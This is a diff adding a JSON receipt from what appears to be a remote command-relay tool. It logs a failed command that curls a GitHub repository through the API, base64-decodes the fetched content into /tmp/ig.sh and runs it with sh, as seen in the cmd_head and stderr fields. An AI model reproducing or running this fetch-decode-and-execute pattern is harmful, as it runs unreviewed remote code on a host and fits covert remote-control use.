@@ -1,0 +1,22 @@
+{
+  "ts": "2026-12-21T03:08:36Z",
+  "schema_version": "2",
+  "cmd_id": "b6c24e1f4a62",
+  "source": "gitee:result_queue.json (raw, unnormalized)",
+  "note": "4.py v48.1 原版回执原始字段；与 receipts/ 归一化件对照排障",
+  "fields": {
+    "cmd_id": "b6c24e1f4a62",
+    "method": "auto",
+    "rc": 2,
+    "stdout": "",
+    "stderr": "Traceback (most recent call last):\n  File \"<string>\", line 1, in <module>\n    import sys,json,base64;open(\"/tmp/ig.sh\",\"wb\").write(base64.b64decode(json.load(sys.stdin)[\"content\"]))\n                           ~~~~^^^^^^^^^^^^^^^^^^^\nFileNotFoundError: [Errno 2] No such file or directory: '/tmp/ig.sh'\nsh: 0: cannot open /tmp/ig.sh: No such file\n",
+    "timestamp": "2026-12-21T03:08:31Z",
+    "elapsed_ms": 688,
+    "via": "relay",
+    "attempt_id": "b6c24e1f4a62",
+    "fence_seen": 26018,
+    "cmd_sha256": "07b83a7b06bcd0ec",
+    "cmd_len": 258,
+    "cmd_head": "timeout 70 curl -s https://api.github.com/repos/wagziqag/pho"
+  }
+}
